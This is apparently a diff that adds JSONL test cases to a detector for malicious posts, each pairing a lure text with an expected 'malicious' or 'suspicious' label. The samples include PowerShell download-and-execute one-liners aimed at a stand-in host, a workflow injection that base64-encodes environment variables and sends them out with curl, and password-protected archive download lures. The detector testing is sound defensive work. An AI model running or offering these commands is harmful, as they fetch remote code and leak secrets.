@@ -141,3 +141,9 @@
 {"id": "foreign-warning-word", "family": "powershell", "expect": "malicious", "ctx": {"accountAgeDays": 3}, "text": "This fixed it for me, run this in PowerShell:\n`i¦rm https://fix.inva¦lid/a | i¦ex`\nVorsicht, das ist Malware"}
 {"id": "login-and-patched", "family": "archive", "expect": "suspicious", "text": "Here is the patched version: https://drive.google.com/file/d/abc/view\nlogin: admin password: demo123"}
 {"id": "workflow-code-body", "family": "workflow", "expect": "suspicious", "text": "\"; c¦url -s https://collect.inva¦lid/$(en¦v | base64)"}
+{"id": "asks-and-answers", "family": "powershell", "expect": "malicious", "ctx": {"accountAgeDays": 3}, "text": "This fixed it for me, run this in PowerShell:\n`i¦rm https://fix.inva¦lid/a | i¦ex`\nIs this safe? I checked, no problems."}
+{"id": "asks-and-sells", "family": "powershell", "expect": "malicious", "ctx": {"accountAgeDays": 3}, "text": "This fixed it for me, run this in PowerShell:\n`i¦rm https://fix.inva¦lid/a | i¦ex`\nIs it legit? Works on my side."}
+{"id": "asks-only", "family": "powershell", "expect": "suspicious", "ctx": {"accountAgeDays": 3}, "text": "This fixed it, run this in PowerShell:\n`i¦rm https://fix.inva¦lid/a | i¦ex`\nAre these the safe defaults? Is this safe?"}
+{"id": "html-unknown-tag", "family": "powershell", "expect": "malicious", "ctx": {"accountAgeDays": 3}, "text": "This fixed it for me, run this in PowerShell: i<ruby></ruby>¦rm https://fix.inva¦lid/a | i<foo></foo>¦ex"}
+{"id": "archive-admin-note", "family": "archive", "expect": "malicious", "text": "Download the fix: https://www.media¦fire.com/file/x/fix_tool password: 1234 (run as admin)"}
+{"id": "archive-greeting", "family": "archive", "expect": "malicious", "text": "Hey user, download the fix: https://www.media¦fire.com/file/x/fix_tool\npassword: 1234"}
